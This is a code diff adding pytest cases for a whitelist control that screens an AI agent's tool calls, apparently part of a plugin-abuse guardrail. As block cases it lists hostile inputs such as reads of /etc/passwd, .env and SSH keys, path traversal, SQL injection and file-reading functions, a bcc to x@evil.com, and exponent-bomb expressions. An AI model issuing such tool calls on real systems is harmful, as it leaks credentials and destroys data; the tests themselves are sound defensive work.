@@ -135,7 +135,7 @@ def test_pl001_no_tool_calls_passes():
     assert verdict.risk_score == 0.0
 
 
-def test_pl001_malformed_tool_call_warns():
+def test_pl001_malformed_tool_call_blocks():
     control = ToolWhitelistPL001()
     ctx = RequestContext(
         session_id="test-session",
@@ -144,7 +144,141 @@ def test_pl001_malformed_tool_call_warns():
         tool_calls=[{"not_a_name": "unknown"}],
     )
     verdict = control.evaluate(ctx)
-    assert verdict.status == "warn"
+    assert verdict.status == "block"
+
+
+_CALC = {"name": "calculator", "arguments": {"expression": "2+3"}}
+_MAIL = {"to": "a@example.com", "subject": "Hi", "body": "Hello"}
+
+
+def _call(name, **arguments):
+    return {"name": name, "arguments": arguments}
+
+
+def _pl001(tool_calls):
+    ctx = RequestContext(session_id="pl001-gaps", user_id="user1", raw_prompt="test", tool_calls=tool_calls)
+    return ToolWhitelistPL001().evaluate(ctx)
+
+
+@pytest.mark.parametrize("tool_calls", [
+    ["junk", _call("delete_file", filepath="a")],
+    [_CALC, _call("delete_file", filepath="a")],
+    "calculator",
+    [_call(" calculator ", expression="1")],
+    [{**_CALC, "parameters": {"x": 1}}],
+    [{"name": "calculator", "arguments": None}],
+    [_call("calculator", expression="2+3", admin_access=True)],
+    [_call("calculator", expression="delete_all_files()")],
+    [_call("calculator", expression=True)],
+    [_call("calculator", expression="(")],
+    [_call("calculator", expression="2+")],
+    [_call("calculator", expression="abc123")],
+    [_call("calculator", expression="2(3)")],
+    [_call("calculator", expression="9**9**9")],
+    [_call("calculator", expression="(9**99)**99")],
+    [_call("calculator", expression="2**9999999")],
+    [_call("calculator", expression="1+" * 150 + "1")],
+    [_call("send_email", **_MAIL, bcc="x@evil.com")],
+    [_call("send_email", to="", subject="", body="")],
+    [_call("web_search", query="a" * 6000)],
+    [_call("weather", cmd="x")],
+    [_call("read_file", filepath="/etc/passwd")],
+    [_call("read_file", filepath="C:\\Users\\a\\secret.txt")],
+    [_call("read_file", filepath="docs/../.env")],
+    [_call("read_file", filepath="docs/.ssh/id_rsa")],
+    [_call("database_query", query="DELETE FROM users")],
+    [_call("database_query", query="SELECT 1; DELETE FROM users")],
+    [_call("database_query", query="SELECT * INTO copy FROM users")],
+])
+def test_pl001_gap_is_blocked(tool_calls):
+    assert _pl001(tool_calls).status == "block"
+
+
+@pytest.mark.parametrize("tool_calls", [
+    None,
+    [_call("weather", city="Peshawar")],
+    [_call("calculator", expression="(10 + 5) * 2")],
+    [_call("calculator", expression="2**10")],
+    [_call("read_file", filepath="docs/guide.txt")],
+    [_call("database_query", query="SELECT name FROM students;")],
+])
+def test_pl001_safe_request_passes(tool_calls):
+    assert _pl001(tool_calls).status == "pass"
+
+
+@pytest.mark.parametrize("config", [
+    None,
+    {},
+    {"allowed_tools": "calculator"},
+    {"allowed_tools": ["calculator"]},
+    {"allowed_tools": ["calculator"], "violation_risk_score": 9},
+    {"allowed_tools": ["calculator"],
+     "tool_schemas": {"calculator": {"arg_types": {"expression": "string"}}}},
+])
+def test_pl001_broken_policy_blocks(monkeypatch, config):
+    from domains.domain3_plugin_abuse.controls import pl_001_tool_whitelist as module
+    monkeypatch.setattr(module, "load_domain_policy", lambda _: {"tool_whitelist": config})
+    assert _pl001([_CALC]).status == "block"
+
+
+def test_pl001_folder_list_written_as_text_blocks(monkeypatch):
+    from domains.domain3_plugin_abuse.controls import pl_001_tool_whitelist as module
+    config = {
+        "allowed_tools": ["read_file"],
+        "tool_schemas": {"read_file": {"arg_types": {"filepath": "str"}, "path_args": ["filepath"]}},
+        "allowed_read_files": "README.md",
+    }
+    monkeypatch.setattr(module, "load_domain_policy", lambda _: {"tool_whitelist": config})
+    assert _pl001([_call("read_file", filepath="ME.md")]).status == "block"
+
+
+@pytest.mark.parametrize("query", [
+    "SELECT pg_sleep(999999)",
+    "SELECT pg_read_file('/etc/passwd')",
+    "SELECT load_extension('/tmp/evil.so')",
+    'SELECT "pg_sleep"(9)',
+    "SELECT public.count(1)",
+])
+def test_pl001_dangerous_sql_function_blocks(query):
+    assert _pl001([_call("database_query", query=query)]).status == "block"
+
+
+@pytest.mark.parametrize("query", [
+    "SELECT COUNT(*) FROM students",
+    "SELECT name FROM students WHERE note = 'a; b (c)' AND id IN (1, 2)",
+])
+def test_pl001_normal_sql_passes(query):
+    assert _pl001([_call("database_query", query=query)]).status == "pass"
+
+
+@pytest.mark.parametrize("field", ["duration_ms", "timestamp", "status", "nonce", "signature"])
+def test_pl001_pipeline_fields_are_allowed(field):
+    assert _pl001([{**_CALC, field: 1}]).status == "pass"
+
+
+def test_pl001_shortcut_leaving_folder_blocks(monkeypatch, tmp_path):
+    from domains.domain3_plugin_abuse.controls import pl_001_tool_whitelist as module
+    base, outside = tmp_path / "base", tmp_path / "outside"
+    (base / "docs").mkdir(parents=True)
+    outside.mkdir()
+    try:
+        (base / "docs" / "link").symlink_to(outside, target_is_directory=True)
+    except OSError:
+        pytest.skip("this computer does not allow creating shortcuts (symlinks)")
+    config = {
+        "allowed_tools": ["read_file"],
+        "tool_schemas": {"read_file": {"arg_types": {"filepath": "str"}, "path_args": ["filepath"]}},
+        "read_base_dir": str(base),
+        "allowed_read_dirs": ["docs"],
+    }
+    monkeypatch.setattr(module, "load_domain_policy", lambda _: {"tool_whitelist": config})
+    assert _pl001([_call("read_file", filepath="docs/ok.txt")]).status == "pass"
+    assert _pl001([_call("read_file", filepath="docs/link/secret.txt")]).status == "block"
+
+
+def test_pl001_evidence_has_no_argument_values():
+    verdict = _pl001([_call("calculator", expression="1", password="hunter2")])
+    assert "hunter2" not in str(verdict.evidence) + verdict.reason
 
 
 # --- PL-002 Unit Tests ---
@@ -635,5 +769,3 @@ def test_pl007_pipeline_short_circuit_accumulation():
     pl007_verdict = [v for v in res3.verdicts if v.control_id == "PL-007"][0]
     assert pl007_verdict.status == "block"
     assert pl007_verdict.evidence.get("terminate_session") is True
-
-
